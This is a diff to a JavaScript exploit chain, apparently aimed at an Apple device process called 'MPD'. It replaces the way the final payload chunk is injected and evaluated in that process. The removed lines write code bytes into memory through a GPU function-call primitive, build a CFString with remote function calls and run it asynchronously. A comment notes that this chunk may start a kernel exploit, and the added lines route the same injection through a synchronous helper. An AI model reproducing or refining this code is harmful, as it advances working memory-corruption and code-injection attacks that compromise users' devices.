@@ -8177,39 +8177,20 @@
       LOG(`[MPD] SEG-EVAL: chunk_${i} OK`);
     }
 
-    // Last chunk: nowait + poll (may contain start() → kernel exploit)
+    // Last chunk: synchronous eval (same as other chunks)
     if (all_ok && all_chunks.length > 0) {
       let last_chunk = all_chunks[all_chunks.length - 1];
-      LOG(`[MPD] Evaluating last chunk (${last_chunk.length} chars, nowait + poll)...`);
-      let te = new TextEncoder();
-      let code_bytes = te.encode(last_chunk);
-      let code_len = BigInt(code_bytes.length);
-      let code_offset = eval_base;
-      let write_offset = 0;
-      while (write_offset < code_bytes.length) {
-        let sz = BigInt(Math.min(code_bytes.length - write_offset, Number(chunk_size)));
-        for (let i = 0; i < Number(sz); i++) fast_scratchpad_u8[i] = code_bytes[write_offset + i];
-        gpu_fcall(MEMCPY, surface_address + code_offset + BigInt(write_offset), fast_scratchpad, sz);
-        write_offset += Number(sz);
+      // Clear any stale exception from previous evaluateScript calls
+      mpd_objectForKeyedSubscript(ctx, "null"); // reset exception state
+      let ok = eval_code_on_mpd(last_chunk, `chunk_${all_chunks.length - 1}`, eval_base);
+      if (!ok) {
+        LOG(`[MPD] SEG-EVAL: last chunk FAILED`);
+      } else {
+        LOG(`[MPD] SEG-EVAL: last chunk OK`);
       }
-      uwrite8(surface_address + code_offset + code_len, 0n);
-      let code_remote_addr = surface_address_remote + code_offset;
-      let last_cfstr = mpd_fcall(CFSTRINGCREATEWITHBYTES, kCFAllocatorDefault, code_remote_addr, code_len, kCFStringEncodingUTF8, 0n);
-      let cfstr_len = mpd_fcall(CFSTRINGGETLENGTH, last_cfstr);
-      LOG(`[MPD] last chunk CFString: ${last_cfstr.hex()} len=${cfstr_len}`);
-
-      mpd_evaluateScript_nowait(ctx, last_cfstr);
-
-      usleep(500000n); // 500ms
+      // Check exception
       let exception_val = mpd_objectForKeyedSubscript(ctx, "exception");
-      LOG(`[MPD] last chunk exception check: ${exception_val.hex()}`);
-      if (exception_val != 0n) {
-        let exception_str_val = mpd_objectForKeyedSubscript(ctx, "exception.toString()");
-        LOG(`[MPD] last chunk exception toString ptr: ${exception_str_val.hex()}`);
-        let exception_name = mpd_objectForKeyedSubscript(ctx, "exception.constructor.name");
-        LOG(`[MPD] last chunk exception type ptr: ${exception_name.hex()}`);
-        LOG(`[MPD] last chunk exception raw: val=${exception_val} str=${exception_str_val} type=${exception_name}`);
-      }
+      LOG(`[MPD] last chunk exception: ${exception_val.hex()}`);
     }
 
     // Poll markers every 2s for up to 120s (read-only, no fcall interference)
